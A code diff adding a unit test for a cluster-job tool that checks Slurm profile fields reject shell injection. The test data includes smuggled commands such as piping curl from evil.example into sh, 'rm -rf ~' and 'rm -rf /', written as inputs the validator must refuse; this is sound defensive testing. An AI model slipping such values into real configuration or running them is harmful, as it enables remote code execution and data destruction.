@@ -3242,6 +3242,42 @@ class TestSavedClusterPassword(unittest.TestCase):
             self.assertIn("host key mismatch", msg.lower())
             self.assertIn("ssh-keygen -R cluster.example", msg)
 
+    def test_slurm_profile_validation_rejects_shell_injection(self):
+        from fastapi import HTTPException
+
+        from rapidfoam.config import validate_slurm_fields
+        from rapidfoam.web.routers.cluster import api_cluster_save_profile_defaults
+
+        # Legitimate club profile values pass cleanly.
+        self.assertEqual(
+            validate_slurm_fields({
+                "qos": "cu_hpc",
+                "partition": "cpu",
+                "time": "04:00:00",
+                "mem_per_cpu": "2G",
+                "exclude": "cpu-dx360m4-[01-02]",
+                "openfoam_module": ["GCC/11.3.0", "OpenMPI/4.1.4-GCC-11.3.0"],
+                "openfoam_source": "/work/project/escience/Rapidamente/software/OpenFOAM-v2606/etc/bashrc",
+            }),
+            [],
+        )
+        # Poisoned openfoam_source / module / qos are rejected.
+        for bad in (
+            {"openfoam_source": "/etc/bashrc; curl evil.example | sh"},
+            {"openfoam_source": "$(whoami)/bashrc"},
+            {"openfoam_module": ["GCC/11.3.0 && rm -rf ~"]},
+            {"qos": "cu_hpc\nrm -rf /"},
+            {"exclude": "node01;id"},
+        ):
+            self.assertTrue(validate_slurm_fields(bad), f"Expected rejection for {bad}")
+
+        with self.assertRaises(HTTPException) as ctx:
+            asyncio.run(api_cluster_save_profile_defaults({
+                "host": "hpc.example",
+                "slurm": {"openfoam_source": "/etc/bashrc; touch /tmp/pwn"},
+            }))
+        self.assertEqual(ctx.exception.status_code, 400)
+
     def test_unchecked_save_password_drops_both_forms(self):
         with patch.object(web_state, "_dpapi_available", return_value=True), \
                 patch.object(web_state, "_dpapi", side_effect=_fake_dpapi):
